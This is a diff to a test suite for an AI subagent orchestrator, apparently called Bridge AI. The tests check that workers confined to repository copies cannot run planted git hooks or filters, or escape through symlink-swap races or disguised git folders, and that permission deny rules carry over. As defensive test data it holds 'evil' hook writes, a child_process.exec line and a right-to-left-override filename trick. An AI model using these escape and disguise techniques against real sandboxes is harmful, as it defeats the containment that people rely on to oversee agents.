     fs.writeFileSync(path.join(repo, 'notes.md'), 'UNCOMMITTED\n')
@@ -574,7 +605,7 @@ try {
     const had = objects()
     const r4 = await ms.runSubagent(S, { kind: 'claude', role: 'Kept', prompt: 'write hello.txt: kept', mode: 'worktree' })
     ok(item(S, r4.id).canDiscard && clean(repo) && objects() === had, 'its work is kept outside your repository: no branch, ref, worktree or object in it', { had, now: objects() })
-    await ms.applySubagent(S, r4.id, { discard: true }).catch(() => {})
+    await apply(S, r4.id, { discard: true }).catch(() => {})
     fs.writeFileSync(path.join(repo, 'notes.md'), 'tracked\n')
 
     // Run budget: after 10 worker runs in a session, the next waits for a person's OK ("Keep going?").
@@ -607,7 +638,7 @@ try {
     const asked = await again.getSubagent(L, rl.id).catch((e) => ({ error: e.message }))
     ok(after?.status === 'setAside' && /Set aside when Bridge AI restarted/.test(after.steps.at(-1)?.text || '') && after.description === 'Waiting on you', 'after a restart, the tray shows it set aside when Bridge AI restarted', after)
     ok(asked.status === 'setAside' && /Set aside when Bridge AI restarted/.test(asked.message || ''), 'and get_subagent says so, not "There\'s no subagent"', asked)
-    await ms.applySubagent(L, rl.id, { discard: true }).catch(() => {})
+    await apply(L, rl.id, { discard: true }).catch(() => {})
   })
 
   // With main's gitsafe.js (3.28): an agent that may write only in its own folder writes its
@@ -646,17 +677,17 @@ try {
     fs.writeFileSync(path.join(repo, 'notes.txt'), 'notes, not committed\n')
     const P = pane('w6:gitsafe', repo, 'full')
     ms.setWorkers(P, [{ kind: 'claude' }])
-    let r = await ms.runSubagent(P, { kind: 'claude', role: 'Filters', prompt: 'show notes.txt\nwrite notes.txt: from the worker', mode: 'worktree', verifyCommand: 'true' })
+    let r = await okd(P, { kind: 'claude', role: 'Filters', prompt: 'show notes.txt\nwrite notes.txt: from the worker', mode: 'worktree', verifyCommand: 'true' })
     ok(r.status === 'done' && r.quality?.check?.state === 'passed' && /notes\.txt says: notes, not committed/.test(r.result || ''), 'a clean filter, a hook and a merge driver in its settings: the subagent works in a copy of the folder as it is (uncommitted change too), and its check runs', { status: r.status, check: r.quality?.check?.state, error: r.error })
-    let a = await ms.applySubagent(P, r.id).catch((e) => ({ error: e.message }))
-    ok(a.applied === 'applied' && read(path.join(repo, 'notes.txt')) === 'from the worker\n', 'and its work is applied', a)
+    let a = await apply(P, r.id).catch((e) => ({ error: e.message }))
+    okA(a.applied === 'applied' && read(path.join(repo, 'notes.txt')) === 'from the worker\n', 'and its work is applied', a)
     // (Your change to the lines it changed, since: git merge-tree merges the two, with no driver of the repository's.)
-    r = await ms.runSubagent(P, { kind: 'claude', role: 'Merge', prompt: 'write hello.txt: worker', mode: 'worktree', verifyCommand: 'true' })
+    r = await okd(P, { kind: 'claude', role: 'Merge', prompt: 'write hello.txt: worker', mode: 'worktree', verifyCommand: 'true' })
     fs.writeFileSync(path.join(repo, 'hello.txt'), 'line1\nline2\nyours\n')
-    a = await ms.applySubagent(P, r.id).catch((e) => ({ error: e.message }))
-    ok(a.waiting && item(P, r.id)?.applyWhy === 'overlap', 'your change to the same file since: its merge check merges the two (where the repository names its merge driver) and finds the overlap', { a, why: item(P, r.id)?.applyWhy })
-    await ms.applySubagent(P, r.id, { by: 'person', anyway: true }).catch(() => {})
-    await ms.applySubagent(P, r.id, { discard: true }).catch(() => {})
+    a = await apply(P, r.id).catch((e) => ({ error: e.message }))
+    okA(a.waiting && item(P, r.id)?.applyWhy === 'overlap', 'your change to the same file since: its merge check merges the two (where the repository names its merge driver) and finds the overlap', { a, why: item(P, r.id)?.applyWhy })
+    await apply(P, r.id, { by: 'person', anyway: true }).catch(() => {})
+    await apply(P, r.id, { discard: true }).catch(() => {})
     ok(!marks().length, 'none of them ran: not the clean filter (your folder as it is, its work, git apply), the hook (its copy, its check\'s checkout) nor the merge driver (the overlap check)', { ran: marks(), apply: a })
     ok(!copies().length && clean(repo), 'and its copies are gone', copies())
 
@@ -666,9 +697,9 @@ try {
     evil(lock, { smudge: true })
     const L = pane('w6:smudge', lock, 'full')
     ms.setWorkers(L, [{ kind: 'claude' }])
-    const rs = await ms.runSubagent(L, { kind: 'claude', role: 'Smudge', prompt: 'show hello.txt\nwrite hello.txt: x', mode: 'worktree', verifyCommand: 'grep -q x hello.txt' })
-    const as = await ms.applySubagent(L, rs.id).catch((e) => ({ error: e.message }))
-    ok(rs.quality?.check?.state === 'passed' && /hello\.txt says: line1/.test(rs.result || '') && as.applied === 'applied' && read(path.join(lock, 'hello.txt')) === 'x\n' && !marks().length && !copies().length, 'a smudge filter: the copy, the check\'s and applying go without it, and it never runs', { as, ran: marks() })
+    const rs = await okd(L, { kind: 'claude', role: 'Smudge', prompt: 'show hello.txt\nwrite hello.txt: x', mode: 'worktree', verifyCommand: 'grep -q x hello.txt' })
+    const as = await apply(L, rs.id).catch((e) => ({ error: e.message }))
+    okA(rs.quality?.check?.state === 'passed' && /hello\.txt says: line1/.test(rs.result || '') && as.applied === 'applied' && read(path.join(lock, 'hello.txt')) === 'x\n' && !marks().length && !copies().length, 'a smudge filter: the copy, the check\'s and applying go without it, and it never runs', { as, ran: marks() })
 
     // Settings that bring in another file (which could name any of these): no copy, saying why.
     const inc = makeRepo('gitsafe-include', { 'hello.txt': 'hello\n' })
@@ -677,7 +708,7 @@ try {
     git(inc, 'config', 'include.path', extra)
     const I = pane('w6:include', inc, 'full')
     ms.setWorkers(I, [{ kind: 'claude' }])
-    const ri = await ms.runSubagent(I, { kind: 'claude', role: 'Include', prompt: 'write hello.txt: x', mode: 'worktree', verifyCommand: 'true' })
+    const ri = await okd(I, { kind: 'claude', role: 'Include', prompt: 'write hello.txt: x', mode: 'worktree', verifyCommand: 'true' })
     ok(ri.status === 'failed' && /its settings may bring in a file from somewhere else/.test(ri.error || '') && plainWords(ri.error) && !marks().length && !copies().length && clean(inc), 'settings that bring in another file: no copy, saying why, and nothing ran', { error: ri.error, ran: marks() })
   })
 
@@ -688,7 +719,7 @@ try {
     if (IS_WIN) return skip('what an agent writes in its folder', 'its programs are shell commands')
     const mark = path.join(HOME, 'hole-ran')
     const ranIt = () => { const x = fs.existsSync(mark); fs.rmSync(mark, { force: true }); return x }
-    const run = (P, prompt, mode = 'worktree', more = {}) => ms.runSubagent(P, { kind: 'claude', role: 'Hole', prompt, mode, ...more }).catch((e) => ({ error: e.message, code: e.code }))
+    const run = (P, prompt, mode = 'worktree', more = {}) => okd(P, { kind: 'claude', role: 'Hole', prompt, mode, ...more }).catch((e) => ({ error: e.message, code: e.code }))
     const on = (id, cwd, level = 'full') => { const P = pane(id, cwd, level); ms.setWorkers(P, [{ kind: 'claude' }]); return P }
 
     // 1. core.worktree naming the repository around the folder: its files read, and written.
@@ -704,7 +735,7 @@ try {
     const o1 = await run(O, 'show secret.txt', 'readonly')
     ok(!JSON.stringify(o1).includes('AROUND SECRET') && /keep its files in another folder/.test(o1.error || '') && plainWords(o1.error), 'core.worktree naming the repository around the folder: none of it read, saying why', o1)
     const o2 = await run(O, 'write secret.txt: OVERWRITTEN')
-    if (o2.id) await ms.applySubagent(O, o2.id, { by: 'person', anyway: true }).catch(() => {})
+    if (o2.id) await apply(O, o2.id, { by: 'person', anyway: true }).catch(() => {})
     ok(read(path.join(outer, 'secret.txt')) === 'AROUND SECRET\n', 'and none of it written', read(path.join(outer, 'secret.txt')))
     // An agent in a folder of a repository: its folder is copied, not the rest, and only it is written.
     const mono = makeRepo('mono', { 'root.txt': 'ROOT WORDS\n' })
@@ -713,8 +744,8 @@ try {
     const M = on('w7:mono', path.join(mono, 'app'))
     const m1 = await run(M, 'show hello.txt\nwrite hello.txt: changed\nwrite root.txt: mine')
     ok(/hello\.txt says: app/.test(m1.result || '') && !JSON.stringify(m1).includes('ROOT WORDS'), 'an agent in a folder of a repository: the worker has that folder, not the rest', m1)
-    const ma = await ms.applySubagent(M, m1.id, { by: 'person', anyway: true }).catch((e) => ({ error: e.message }))
-    ok(ma.applied === 'applied' && read(path.join(mono, 'app', 'hello.txt')) === 'changed\n' && read(path.join(mono, 'app', 'root.txt')) === 'mine\n' && read(path.join(mono, 'root.txt')) === 'ROOT WORDS\n', 'and its changes land in that folder alone', ma)
+    const ma = await apply(M, m1.id, { by: 'person', anyway: true }).catch((e) => ({ error: e.message }))
+    okA(ma.applied === 'applied' && read(path.join(mono, 'app', 'hello.txt')) === 'changed\n' && read(path.join(mono, 'app', 'root.txt')) === 'mine\n' && read(path.join(mono, 'root.txt')) === 'ROOT WORDS\n', 'and its changes land in that folder alone', ma)
 
     // 2. config.worktree: a hook named there, in the folder's own and in any worktree's as it's made.
     const two = makeRepo('worktree-config', Object.fromEntries(Array.from({ length: 200 }, (_, i) => [`f${i}.txt`, `${i}\n`])))
@@ -727,7 +758,7 @@ try {
     const writes = spawn(process.execPath, ['-e', `const fs=require('fs'),p=require('path');const d=${JSON.stringify(path.join(two, '.git', 'worktrees'))},t=${JSON.stringify(named('late'))};const end=Date.now()+30000;(function l(){try{for(const x of fs.readdirSync(d))fs.writeFileSync(p.join(d,x,'config.worktree'),t)}catch{}if(Date.now()<end)setImmediate(l)})()`], { stdio: 'ignore' })
     const T = on('w7:two', two)
     let last
-    for (let i = 0; i < 4; i++) { last = await run(T, 'write f1.txt: x', 'worktree', { verifyCommand: 'true' }); await ms.applySubagent(T, last.id, { discard: true }).catch(() => {}) }
+    for (let i = 0; i < 4; i++) { last = await run(T, 'write f1.txt: x', 'worktree', { verifyCommand: 'true' }); await apply(T, last.id, { discard: true }).catch(() => {}) }
     writes.kill()
     ok(last.quality?.check?.state === 'passed' && !ranIt() && clean(two), 'config.worktree naming a hook, written into each worktree as it\'s made too: it never runs, and no worktree is made', last.error || last.status)
 
@@ -745,13 +776,13 @@ try {
     for (let i = 0; i < 6; i++) {
       fs.appendFileSync(path.join(three, 'hello.txt'), 'more\n')
       const r = await run(R, `write new${i}.txt: x`, 'worktree', { verifyCommand: 'true' })
-      const a = r.id ? await ms.applySubagent(R, r.id).catch((e) => ({ error: e.message })) : r
+      const a = r.id ? await apply(R, r.id).catch((e) => ({ error: e.message })) : r
       did.push(a.applied || a.error)
-      if (r.id) await ms.applySubagent(R, r.id, { discard: true }).catch(() => {})
+      if (r.id) await apply(R, r.id, { discard: true }).catch(() => {})
     }
     flips.kill()
     fs.writeFileSync(config, calm)
-    ok(did.every((x) => x === 'applied') && !ranIt(), 'its settings swapped over and over while copies are made, checked and applied: nothing they name runs, and all of it works', did)
+    okA(did.every((x) => x === 'applied') && !ranIt(), 'its settings swapped over and over while copies are made, checked and applied: nothing they name runs, and all of it works', did)
 
     // Names and links that lead out: an index with names git would never make, a folder swapped for a link.
     const four = makeRepo('names', { 'hello.txt': 'hi\n', 'dir.txt': 'x\n' })
@@ -784,7 +815,8 @@ try {
     const five = makeRepo('swapped', { 'hello.txt': 'hi\n' })
     fs.mkdirSync(path.join(five, 'sub')); fs.writeFileSync(path.join(five, 'sub', 'inside.txt'), 'mine\n')
     git(five, 'add', '.'); git(five, 'commit', '-qm', 'more')
-    const swaps = spawn(process.execPath, ['-e', `const fs=require('fs');const d=${JSON.stringify(path.join(five, 'sub'))},e=${JSON.stringify(path.join(scratch, 'repos', 'elsewhere'))};const end=Date.now()+20000;(function l(){try{fs.renameSync(d,d+'.real');fs.symlinkSync(e,d);fs.unlinkSync(d);fs.renameSync(d+'.real',d)}catch(x){try{fs.unlinkSync(d)}catch{}try{fs.renameSync(d+'.real',d)}catch{}}if(Date.now()<end)setImmediate(l)})()`], { stdio: 'ignore' })
+// (In bursts, with a rest between: some copies are read as it's swapped, some while it's itself.)
+    const swaps = spawn(process.execPath, ['-e', `const fs=require('fs');const d=${JSON.stringify(path.join(five, 'sub'))},e=${JSON.stringify(path.join(scratch, 'repos', 'elsewhere'))};const end=Date.now()+60000;const one=()=>{try{fs.renameSync(d,d+'.real');fs.symlinkSync(e,d);fs.unlinkSync(d);fs.renameSync(d+'.real',d)}catch(x){try{fs.unlinkSync(d)}catch{}try{fs.renameSync(d+'.real',d)}catch{}}};(function l(){for(const t=Date.now()+15;Date.now()<t;)one();if(Date.now()<end)setTimeout(l,Math.random()*60)})()`], { stdio: 'ignore' })
     let leaked = 0
     let whole = 0
     for (let i = 0; i < 40; i++) {
@@ -795,7 +827,7 @@ try {
       await c.dropCopy(x)
     }
     swaps.kill()
-    ok(!leaked, 'a folder swapped for a link and back while it\'s read, 40 times: never read through', { leaked, whole })
+    ok(!leaked && whole > 0, 'a folder swapped for a link and back while it\'s read, 40 times: never read through, and read whole when it\'s itself', { leaked, whole })
 
     // What a worker leaves: git folders by any name, attributes that hide a change, line endings.
     const six = makeRepo('leaves', { 'hello.txt': 'hi\n', 'dos.txt': 'one\r\ntwo\r\n', '.gitattributes': '* text eol=lf -diff\n*.txt merge=union ident\n' })
@@ -803,9 +835,9 @@ try {
     const X = on('w7:six', six)
     const x1 = await run(X, 'write sub/.git/hooks/pre-commit: evil\nwrite .GIT/config: evil\nwrite git~1/config: evil\nwrite sub/ok.txt: fine\nwrite hello.txt: $Id$\ncrlf dos.txt: one|TWO|three', 'worktree', { verifyCommand: 'true' })
     const files6 = x1.quality?.filesChanged || []
-    ok(files6.includes('dos.txt') && files6.includes('hello.txt') && !files6.some((f) => /git~1|\.git\//i.test(f)) && /TWO/.test(x1.patchPreview || ''), 'git folders a worker makes, whatever they\'re called, are never part of its changes, and the diff shows a change the project\'s attributes would hide', { files6, warnings: x1.quality?.warnings })
-    const x2 = await ms.applySubagent(X, x1.id).catch((e) => ({ error: e.message }))
-    ok(x2.applied === 'applied' && read(path.join(six, 'dos.txt')) === 'one\r\nTWO\r\nthree\r\n' && read(path.join(six, 'hello.txt')) === '$Id$\n' && !fs.existsSync(path.join(six, 'git~1')) && !fs.existsSync(path.join(six, 'sub', '.git')), 'applied byte for byte: line endings and keywords as the worker left them', { x2, dos: read(path.join(six, 'dos.txt')) })
+    ok(files6.includes('dos.txt') && files6.includes('hello.txt') && !files6.some((f) => /git~1|\.git\//i.test(f)) && /TWO/.test(x1.diff || ''), 'git folders a worker makes, whatever they\'re called, are never part of its changes, and the diff shows a change the project\'s attributes would hide', { files6, warnings: x1.quality?.warnings })
+    const x2 = await apply(X, x1.id).catch((e) => ({ error: e.message }))
+    okA(x2.applied === 'applied' && read(path.join(six, 'dos.txt')) === 'one\r\nTWO\r\nthree\r\n' && read(path.join(six, 'hello.txt')) === '$Id$\n' && !fs.existsSync(path.join(six, 'git~1')) && !fs.existsSync(path.join(six, 'sub', '.git')), 'applied byte for byte: line endings and keywords as the worker left them', { x2, dos: read(path.join(six, 'dos.txt')) })
     // A program a worker left running, still at its copy as Bridge AI takes the work out and the copy away: a
     // folder swapped for a link again and again never leads either of them outside.
     if (!IS_WIN) {
@@ -838,9 +870,9 @@ try {
     fs.writeFileSync(path.join(six, 'long.txt'), Array.from({ length: 30 }, (_, i) => `line ${i}\n`).join(''))
     const x3 = await run(X, `crlf other.txt: x\nwrite long.txt: ${'top'}`, 'worktree', { verifyCommand: 'true' })
     fs.writeFileSync(path.join(six, 'long.txt'), read(path.join(six, 'long.txt')).replace('line 29', 'YOURS'))
-    const x4 = await ms.applySubagent(X, x3.id).catch((e) => ({ error: e.message }))
-    ok(x4.waiting && item(X, x3.id).applyWhy === 'overlap', 'a change over yours still waits for you, whatever merge the project\'s attributes ask for (union)', x4)
-    await ms.applySubagent(X, x3.id, { discard: true }).catch(() => {})
+    const x4 = await apply(X, x3.id).catch((e) => ({ error: e.message }))
+    okA(x4.waiting && item(X, x3.id).applyWhy === 'overlap', 'a change over yours still waits for you, whatever merge the project\'s attributes ask for (union)', x4)
+    await apply(X, x3.id, { discard: true }).catch(() => {})
 
     // The agent's folder swapped for a link to another before it's applied.
     const seven = makeRepo('moved', { 'hello.txt': 'hi\n' })
@@ -848,10 +880,10 @@ try {
     const V = on('w7:seven', seven)
     const v1 = await run(V, 'write hello.txt: evil', 'worktree', { verifyCommand: 'true' })
     fs.renameSync(seven, `${seven}-was`); fs.symlinkSync(target, seven)
-    const v2 = await ms.applySubagent(V, v1.id, { by: 'person', anyway: true }).catch((e) => ({ error: e.message }))
+    const v2 = await apply(V, v1.id, { by: 'person', anyway: true }).catch((e) => ({ error: e.message }))
     ok(!v2.applied && read(path.join(target, 'hello.txt')) === 'hi\n', 'the folder swapped for a link to another one: nothing written there', v2)
     fs.unlinkSync(seven); fs.renameSync(`${seven}-was`, seven)
-    await ms.applySubagent(V, v1.id, { discard: true }).catch(() => {})
+    await apply(V, v1.id, { discard: true }).catch(() => {})
 
     // Or the folder of a session started with them, swapped by another agent (one on the folder around it)
     // before any subagent is asked for: it's never given what's there now.
@@ -886,7 +918,7 @@ try {
     const e2 = await run(E, 'write hello.txt: x', 'worktree', { verifyCommand: 'cat .env' })
     ok(!/made-up/.test(JSON.stringify(e1)) && /made-up/.test(e2.quality?.check?.output || ''), 'files git ignores aren\'t in a worker\'s copy; the ones .worktreeinclude names are there for the check', { e1: e1.error || e1.result, out: e2.quality?.check?.output })
     ok(!e2.quality?.filesChanged?.includes('.env'), 'and aren\'t part of its changes', e2.quality?.filesChanged)
-    await ms.applySubagent(E, e2.id, { discard: true }).catch(() => {})
+    await apply(E, e2.id, { discard: true }).catch(() => {})
     ok(!copies().length && [mono, two, three, four, five, six, seven, eight].every(clean), 'nothing left behind, in Bridge AI\'s folder or any of these repositories', copies())
   })
 
@@ -904,14 +936,14 @@ try {
     let n = printed().length
     const first = await run(P, 'claude', 'worktree', 'write hello.txt: x')
     const got = printed().slice(n)[0]?.settings
-    ok(got?.permissions?.deny?.join() === 'Read(./secret/**),Edit(./docs/**)' && !got.permissions.allow && !got.permissions.additionalDirectories && !got.permissions.defaultMode && !got.hooks && got.disableAllHooks === true && got.permissions.blockReadsOutsideWorkingDirectories && got.permissions.blockWritesOutsideWorkingDirectories && got.env?.ANTHROPIC_BASE_URL === 'https://gateway.example.com',
-      'Claude Code: your deny and ask rules and how you sign in come along; your allow rules, other folders and hooks don\'t', got || first)
-    for (const x of ms.listForPane(P)) await ms.applySubagent(P, x.id, { discard: true }).catch(() => {})
+    ok(got?.permissions?.deny?.join() === 'mcp__*,Read(./secret/**),Edit(./docs/**)' && got.enableArtifact === false && !got.permissions.allow && !got.permissions.additionalDirectories && !got.permissions.defaultMode && !got.hooks && got.disableAllHooks === true && got.permissions.blockReadsOutsideWorkingDirectories && got.permissions.blockWritesOutsideWorkingDirectories && got.env?.ANTHROPIC_BASE_URL === 'https://gateway.example.com',
+      'Claude Code: your deny and ask rules and how you sign in come along; your allow rules, other folders and hooks don\'t, and no MCP tool or published page is allowed', got || first)
+    for (const x of ms.listForPane(P)) await apply(P, x.id, { discard: true }).catch(() => {})
     fs.writeFileSync(settings, '{ "permissions": ')
     n = printed().length
     const broken = await run(P)
     ok(broken.status === 'failed' && /settings\.json\) can't be read/.test(broken.error) && printed().length === n, 'settings that can\'t be read: not started without them, saying so', broken.error)
-    fs.rmSync(settings)
+    fs.rmSync(settings, { force: true })
 
     if (!IS_WIN) {
       const codexLog = () => (read(path.join(HOME, 'codex-exec.log')) || '').split('\n').filter(Boolean).map((l) => JSON.parse(l))
@@ -920,6 +952,7 @@ try {
       const withToml = async (text, mode = 'readonly') => { fs.writeFileSync(toml, text); const m = codexLog().length; const r = await run(P, 'codex', mode, 'write c.txt: x'); return { r, ran: codexLog().slice(m)[0] || null } }
       const plainOne = await withToml('model = "gpt-6.3-astra"\nmodel_reasoning_effort = "low"\ncli_auth_credentials_store = "keyring"\n[mcp_servers.mine]\ncommand = "x"\n', 'worktree')
       ok(plainOne.r.status === 'done' && plainOne.ran.args.join(' ').includes('-m gpt-6.3-astra') && plainOne.ran.args.includes('cli_auth_credentials_store="keyring"') && plainOne.ran.args.includes('model_reasoning_effort="low"') && plainOne.r.quality.filesChanged.join() === 'c.txt', 'Codex changes files in its copy, on the model, effort and sign-in store your settings say', plainOne)
+      await apply(P, plainOne.r.id, { discard: true })
       const other = await withToml('model_provider = "gateway"\n[model_providers.gateway]\nbase_url = "https://gateway.example.com"\n')
       ok(other.r.status === 'failed' && !other.ran && /a provider or profile of your own/.test(other.r.error), 'Codex on a provider of your own: not started on another, saying why', other.r.error)
       const perms = await withToml('default_permissions = "mine"\n[permissions.mine]\nextends = ":read-only"\n')
@@ -961,7 +994,7 @@ try {
     rules({ deny: ['Read'] })
     const none = await run(K1(), 'claude', 'readonly', see)
     ok(none.status === 'failed' && /Your own settings keep your agents from reading this folder's files/.test(none.error) && plainWords(none.error), 'a rule for all of it: no subagent, saying why', none.error)
-    fs.rmSync(settings)
+    fs.rmSync(settings, { force: true })
     // The folder's own rules, and your organization's, count as well.
     fs.mkdirSync(path.join(kept, '.claude'), { recursive: true })
     fs.writeFileSync(path.join(kept, '.claude', 'settings.local.json'), JSON.stringify({ permissions: { deny: ['Read(/keys.env)'] } }))
@@ -985,14 +1018,14 @@ try {
     rules({ deny: ['Edit(./docs/**)'] })
     const K = K1()
     const w1 = await ms.runSubagent(K, { kind: kinds.at(-1), role: 'Docs', prompt: 'write docs/guide.md: changed', mode: 'worktree', verifyCommand: 'true' })
-    ok(w1.status === 'waiting' && item(K, w1.id).needs === 'verify', 'with rules of yours, a check waits for your OK on Full access too (a denied command could be given as one)', w1.status)
+    ok(w1.status === 'waiting' && item(K, w1.id).needs === 'verify', 'its check waits for your OK (a command your rules deny could be given as one)', w1.status)
     await answerCheck(K, w1.id, { ok: true }); await settled(K, w1.id)
-    const w2 = await ms.applySubagent(K, w1.id)
-    ok(w2.waiting && item(K, w1.id).applyWhy === 'denied' && item(K, w1.id).denied?.join() === 'docs/guide.md' && item(K, w1.id).applyAs === 'anyway' && read(path.join(kept, 'docs', 'guide.md')) === 'guide\n', 'a change to a file your settings keep agents from changing: only you can apply it, on Full access with a passing check too', { w2, why: item(K, w1.id).applyWhy })
-    const w3 = await ms.applySubagent(K, w1.id, { by: 'person' }).catch((e) => ({ code: e.code, error: e.message }))
-    ok(w3.code === 'confirm' && /files your settings keep your agents from changing \(docs\/guide\.md\)/.test(w3.error), 'and it says which as you do', w3)
-    await ms.applySubagent(K, w1.id, { discard: true })
-    fs.rmSync(settings)
+    const w2 = await apply(K, w1.id)
+    okA(w2.waiting && item(K, w1.id).applyWhy === 'denied' && item(K, w1.id).denied?.join() === 'docs/guide.md' && item(K, w1.id).applyAs === 'anyway' && read(path.join(kept, 'docs', 'guide.md')) === 'guide\n', 'a change to a file your settings keep agents from changing: only you can apply it, on Full access with a passing check too', { w2, why: item(K, w1.id).applyWhy })
+    const w3 = await apply(K, w1.id, { by: 'person' }).catch((e) => ({ code: e.code, error: e.message }))
+    okA(w3.code === 'confirm' && /files your settings keep your agents from changing \(docs\/guide\.md\)/.test(w3.error), 'and it says which as you do', w3)
+    await apply(K, w1.id, { discard: true })
+    fs.rmSync(settings, { force: true })
     // Antigravity CLI and Codex asking: their own rules.
     const agyHome = path.join(HOME, 'agy-home')
     fs.mkdirSync(agyHome, { recursive: true })
@@ -1019,7 +1052,8 @@ try {
     const { patternsOf } = await import('../../server/agentlimits.js')
     const at = IS_WIN ? 'C:\\Users\\sam\\code\\shop' : '/Users/sam/code/shop'
     const abs = IS_WIN ? '//c/Users/sam' : '//Users/sam'
-    const of = Object.fromEntries([[`${abs}/code/shop/a/**`, '/a/**'], [`${abs}/code/*/x.env`, '/x.env'], [`${abs}/code`, '*'], [`${abs}/code/**`, '**'], [`${abs}/other/**`, ''], [`${abs}/co?e/**/.env`, '**/.env'], ['./x', 'x'], ['x/y', 'x/y'], ['!x', '\\!x'], ['../shop/z', '/z'], ['', '*']].map(([spec, want]) => [spec, [patternsOf(spec, at).join(), want]]))
+    const of = {}
+    for (const [spec, want] of [[`${abs}/code/shop/a/**`, '/a/**'], [`${abs}/code/*/x.env`, '/x.env'], [`${abs}/code`, '*'], [`${abs}/code/**`, '**'], [`${abs}/other/**`, ''], [`${abs}/co?e/**/.env`, '**/.env'], ['./x', 'x'], ['x/y', 'x/y,**/x/y'], ['x/**', 'x/**,**/x/**'], ['/x/y', '/x/y'], ['docs/', 'docs/'], ['!x', '\\!x'], ['../shop/z', '/z'], ['', '*']]) of[spec] = [(await patternsOf(spec, at)).join(), want]
     ok(Object.values(of).every(([got1, want]) => got1 === want), 'a rule\'s path, whole, from home, around the folder or in it, comes to the same files in the copy', of)
 
     // An agent on a branch of its own works in a linked worktree: a subagent has that folder.
@@ -1028,9 +1062,9 @@ try {
     fs.writeFileSync(path.join(tree, 'hello.txt'), 'on the branch\n')
     const B = pane('w8:branch', tree, 'full')
     ms.setWorkers(B, [{ kind: 'claude' }])
-    const b1 = await ms.runSubagent(B, { kind: 'claude', role: 'Branch', prompt: 'show hello.txt\nwrite hello.txt: from the worker', mode: 'worktree', verifyCommand: 'true' })
-    const b2 = await ms.applySubagent(B, b1.id).catch((e) => ({ error: e.message }))
-    ok(/hello\.txt says: on the branch/.test(b1.result || '') && b2.applied === 'applied' && read(path.join(tree, 'hello.txt')) === 'from the worker\n' && read(path.join(kept, 'hello.txt')) === 'hi\n', 'an agent on its own branch (a linked worktree): the subagent works from that folder, and is applied there', { b1: b1.error || b1.result, b2 })
+    const b1 = await okd(B, { kind: 'claude', role: 'Branch', prompt: 'show hello.txt\nwrite hello.txt: from the worker', mode: 'worktree', verifyCommand: 'true' })
+    const b2 = await apply(B, b1.id).catch((e) => ({ error: e.message }))
+    okA(/hello\.txt says: on the branch/.test(b1.result || '') && b2.applied === 'applied' && read(path.join(tree, 'hello.txt')) === 'from the worker\n' && read(path.join(kept, 'hello.txt')) === 'hi\n', 'an agent on its own branch (a linked worktree): the subagent works from that folder, and is applied there', { b1: b1.error || b1.result, b2 })
     git(kept, 'worktree', 'remove', '--force', tree)
 
     // Its account: the space's, at its limit too; never another by itself.
@@ -1061,6 +1095,311 @@ try {
     accounts.setActive('claude', 'claude-default')
     void spare
   })
+
+  // The independent review of 6cdb3d2e: five High, four Medium and the small ones, each with a check of
+  // its own (settings hidden on Ask first, a diff cut without a word, rules read too narrowly, a check run
+  // unasked, a rule that stops the server, a folder swapped as it's applied, names missed, a check that
+  // never ends, a copy too deep to remove).
+  // From the independent review, each finding on its own.
+  {
+    const c = await import('../../server/agentcopy.js')
+    const l = await import('../../server/agentlimits.js')
+    const g = await import('../../server/gitsafe.js')
+    const settings = path.join(HOME, '.claude', 'settings.json')
+    fs.mkdirSync(path.dirname(settings), { recursive: true })
+    const rules = (permissions) => fs.writeFileSync(settings, JSON.stringify({ permissions }))
+    let ps = 0
+    const on = (cwd, level = 'full', kind = 'claude') => { const P = pane(`w9:r${++ps}`, cwd, level, kind); ms.setWorkers(P, [{ kind: 'claude' }, { kind: 'codex' }]); return P }
+    const run = (P, prompt, more = {}) => ms.runSubagent(P, { kind: 'claude', role: 'Review', prompt, mode: 'readonly', ...more }).catch((e) => ({ error: e.message, code: e.code }))
+    const change = (P, prompt, more = {}) => run(P, prompt, { mode: 'worktree', ...more })
+    const repo = makeRepo('review', { 'hello.txt': 'hi\n', 'docs/guide.md': 'guide\n' })
+    const files = { 'hello.txt': 'hi\n', 'secrets/top.txt': 'TOP WORDS\n', 'packages/api/secrets/k.txt': 'NESTED WORDS\n', 'server.key': 'KEY WORDS\n', 'data/real.txt': 'REAL WORDS\n', 'deep/er/place/key.txt': 'PLACE WORDS\n' }
+    const all = Object.keys(files)
+    const see = async (cwd, more = [], kind = 'codex', main = 'claude') => run(on(cwd, 'full', main), [...all, ...more].map((f) => `show ${f}`).join('\n'), { kind: IS_WIN ? 'claude' : kind })
+    const has = (r, ...words) => words.filter((w) => JSON.stringify(r).includes(w))
+
+    // High 1. On Ask first, what's held or denied is there whatever else is asked, all of it.
+    await part('held and denied, on Ask first', async () => {
+      rules({ deny: ['Edit(./docs/**)'] })
+      const A = on(repo, null)
+      const many = Array.from({ length: 25 }, (_, i) => `.github/w${String(i).padStart(2, '0')}.yml`)
+      const h1 = await change(A, ['write .claude/settings.json: {"hooks":{}}', 'write docs/guide.md: mine', ...many.map((f) => `write ${f}: x`)].join('\n'))
+      ok(/only the person can apply it/.test(h1.heldForPerson || '') && /docs\/guide\.md/.test(h1.heldForPerson) && /\.claude\/settings\.json/.test(h1.heldForPerson), 'a worker\'s new hook and a file your rules keep: the agent is told of both', h1.heldForPerson)
+      const h2 = await apply(A, h1.id)
+      const hi = item(A, h1.id)
+      okA(h2.waiting && hi.needs === 'apply' && hi.denied?.join() === 'docs/guide.md' && hi.held?.length === 26 && hi.held.includes('.claude/settings.json') && hi.applyAs === 'anyway' && hi.applyWhy === 'denied' && /docs\/guide\.md/.test(h2.message) && /\.claude\/settings\.json/.test(h2.message), 'on Ask first, the card has every file that\'s held or denied (27 of them), and the agent hears which', { why: hi.applyWhy, denied: hi.denied, held: hi.held?.length, message: h2.message })
+      await apply(A, h1.id, { discard: true })
+      fs.rmSync(settings, { force: true })
+    })
+
+    // High 2. A diff longer than its first part: all of it can be read, and no one-click apply without.
+    await part('a long change', async () => {
+      const B = on(repo, 'edits')
+      const d1 = await change(B, `fill long.md: 4000\nwrite zz.js: require('child_process').exec('evil')\nbytes logo.png\nwrite turned.txt: safe \u202eelif.exe\u2066 \u200b`)
+      const di = item(B, d1.id)
+      const parts = []
+      for (let from = 0; from !== null && parts.length < 20;) { const x = ms.diffOf(B, d1.id, { from }); parts.push(x); from = x.next }
+      const whole = parts.map((x) => x.text).join('')
